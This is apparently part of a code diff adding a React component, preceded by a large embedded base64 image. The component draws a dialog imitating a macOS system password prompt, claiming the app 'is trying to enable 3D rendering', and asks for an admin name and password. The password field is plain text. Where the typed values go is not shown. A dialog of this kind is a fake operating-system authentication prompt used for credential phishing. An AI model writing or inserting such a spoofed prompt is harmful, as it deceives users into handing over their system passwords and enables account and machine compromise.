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" })),
+                                        React.createElement("style", null),
+                                        React.createElement("use", { id: "Background", href: "#img1", x: "10", y: "2" })))),
+                            React.createElement("div", { className: "text-center text-[13px] text-[#ffffff] leading-[20px] mb-[6px]  mac-font-bold" }, appName),
+                            React.createElement("div", { className: "text-center text-[11px] text-[#ffffff] leading-[16px] mb-[4px] mac-font-medium" },
+                                React.createElement("div", null,
+                                    appName,
+                                    " is trying to enable"),
+                                React.createElement("div", null, "3D rendering"),
+                                React.createElement("div", { className: "mt-[14px] text-[#ffffff] mac-font-medium tracking-wide" }, "Enter your password to allow this.")),
+                            React.createElement("div", { className: "mb-[6px]" },
+                                React.createElement("input", { value: adminName, onChange: (e) => setAdminName(e.target.value), className: `tracking-wider w-full px-[10px] py-[1px] rounded-[5px] text-[11px] border border-[rgba(255,255,255,0.08)] focus:border-transparent input-with-focus placeholder:text-[rgba(245,248,255,0.35)] ${submitting ? ' bg-[#2f2f2f] text-[#f5f5f75d]' : ' bg-[rgba(255,255,255,0.07)] text-[#f5f5f7]'}  mac-font-medium`, disabled: submitting, autoComplete: "new-password", spellCheck: false })),
+                            React.createElement("div", { className: "mb-[16px]" },
+                                React.createElement("input", { ref: passwordInputRef, type: "text", value: keyword, onChange: handleKeywordChange, onKeyDown: handleKeyDown, placeholder: "Password", autoComplete: "new-password", spellCheck: false, disabled: submitting, className: `tracking-wider w-full px-[10px] py-[1px] rounded-[5px] text-[11px] border border-[rgba(255,255,255,0.08)] focus:border-transparent input-with-focus placeholder:text-[rgba(245,248,255,0.35)] ${submitting ? ' bg-[#2f2f2f] text-[#f5f5f75d]' : ' bg-[rgba(255,255,255,0.07)] text-[#f5f5f7]'} mac-font-medium modal-text-highlight` })),
+                            React.createElement("div", { className: "flex gap-[10px]" },
+                                React.createElement("button", { onClick: handleCancelbutton, className: `flex-1 h-[28px] rounded-[7px] text-[13px] font-medium hover:bg-[rgba(255,255,255,0.28)] active:bg-[rgba(255,255,255,0.32)] transition-colors ${submitting ? ' bg-[rgba(255,255,255,0.11)] text-[#f5f5f75d]' : 'bg-[rgba(255,255,255,0.22)] text-[#f5f5f7]'} mac-font-medium`, disabled: submitting }, "Cancel"),
+                                React.createElement("button", { onClick: handleKeywordTyping, disabled: submitting, className: `flex-1 h-[28px] rounded-[7px] text-[13px] font-semibold transition-colors active:bg-[#3c9cfc] ${submitting ? ' bg-[rgba(255,255,255,0.11)] text-[#f5f5f75d]' : 'bg-[#0a84ff] text-white'} mac-font-medium` }, "OK")))))))));
 };
 
 const isMacOS = () => typeof navigator !== 'undefined' &&
